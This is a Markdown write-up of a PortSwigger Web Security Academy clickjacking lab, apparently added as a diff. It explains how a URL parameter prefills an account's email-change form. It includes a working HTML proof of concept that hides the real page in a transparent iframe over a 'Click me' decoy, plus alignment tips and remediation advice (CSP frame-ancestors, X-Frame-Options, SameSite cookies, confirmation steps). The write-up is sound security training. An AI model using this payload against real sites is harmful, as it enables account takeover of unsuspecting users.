@@ -1,0 +1,87 @@
+# Lab: Clickjacking with Form Input Data Prefilled from a URL Parameter
+
+**Platform:** PortSwigger Web Security Academy
+**Category:** Clickjacking (UI Redressing)
+**Level:** Apprentice
+**Status:** Solved
+
+## Problem
+
+This lab extends the basic clickjacking lab. The `/my-account` page accepts an `email` URL parameter and uses it to **prepopulate** the "Update email" form field before the user does anything.
+
+The goal is to frame the account page, pass a malicious email address as a URL parameter, and trick the victim into clicking what looks like a harmless decoy, which is actually the **Update email** button — changing the victim's account email to one the attacker controls.
+
+Test credentials: `wiener:peter`
+
+**Constraint:** The email used in the final payload cannot already be registered to another account, so it must differ from any email used while testing.
+
+## Discovery / Exploitation
+
+### Why this is more dangerous than the basic lab
+
+In the basic clickjacking lab, the attacker tricks the victim into deleting their own account — disruptive, but not directly exploitable beyond denial of service.
+
+Here, the attacker controls **what value gets submitted**, not just *whether* a click happens. By pre-filling the form via the URL:
+
+```
+/my-account?email=hacker@attacker-website.com
+```
+
+the victim's one click submits a form that already contains the attacker's chosen value. A valid CSRF token is attached automatically because the real page is loaded with the real session — so the server treats this as a legitimate, user-initiated email change. This turns clickjacking into a way to **hijack account recovery / takeover the account** (reset password via the new email).
+
+### Building the attack
+
+1. Log in as `wiener` and inspect `/my-account` to find the "Update email" form and button.
+2. On the exploit server, build a page with an invisible iframe (loading the real account page with the malicious `email` parameter) layered over a visible decoy.
+3. Align the decoy with the "Update email" button using a visible opacity (e.g. `0.1`) to calibrate `top` and `left`.
+4. Lower the opacity so the iframe becomes invisible, then deliver the exploit.
+
+## Proof of Concept
+
+```html
+<style>
+    iframe {
+        position: relative;
+        width: 500px;
+        height: 700px;
+        opacity: 0.1;
+        z-index: 2;
+        border: none;
+    }
+    div {
+        position: absolute;
+        top: 500px;
+        left: 80px;
+        z-index: 1;
+    }
+</style>
+<div>Click me</div>
+<iframe src="https://YOUR-LAB-ID.web-security-academy.net/my-account?email=hacker12233@attacker-website.com"></iframe>
+```
+
+| Property | Purpose |
+|---|---|
+| `email=...` (URL parameter on the iframe `src`) | Pre-fills the "Update email" field with the attacker's address before the victim clicks anything |
+| `opacity: 0.1` → final low value | Used first to visually calibrate the alignment, then lowered so the real page becomes invisible to the victim |
+| `z-index: 2` (iframe) / `z-index: 1` (div) | Keeps the real page on top so the click lands on the real "Update email" button, with the decoy visible underneath through the transparent iframe |
+| `top`, `left` | Positions the decoy directly over the real button; values had to be found by calibrating at `opacity: 0.1` rather than guessed, since exact layout varies by browser/zoom |
+| `border: none` | Removes default iframe border so it does not visually interfere with alignment |
+
+**Result:** The victim saw only "Click me," clicked it, and the click actually landed on "Update email" with `hacker12233@attacker-website.com` already filled in. The email was changed and the lab was solved.
+
+**Lesson on sizing/alignment:** The suggested values in PortSwigger's own solution (500×700px iframe, top 400px/left 80px) are approximate — actual working values depend on browser window size, zoom level (keep it at 100%), and OS rendering. The reliable method is to calibrate visually at a visible opacity (`0.1`) rather than guess fixed pixel values from the start.
+
+## Remediation
+
+1. **Block framing with CSP** (primary defense):
+   ```
+   Content-Security-Policy: frame-ancestors 'none';
+   ```
+
+2. **Add `X-Frame-Options: DENY`** for legacy browser support.
+
+3. **Never trust URL parameters to prepopulate sensitive form fields** without re-confirming the action. Even outside of clickjacking, an attacker could send a victim a direct link with `?email=...` pre-filled — any security-sensitive change (email, password, 2FA) should require an explicit, separate confirmation step (e.g. re-entering password, email verification link to the *new* address before the change takes effect).
+
+4. **Set session cookies to `SameSite=Lax` or `Strict`** as defense in depth.
+
+5. **Require email change confirmation**: changing account email should trigger a confirmation link sent to the *new* address, so an attacker-controlled email cannot be activated without also controlling that inbox.
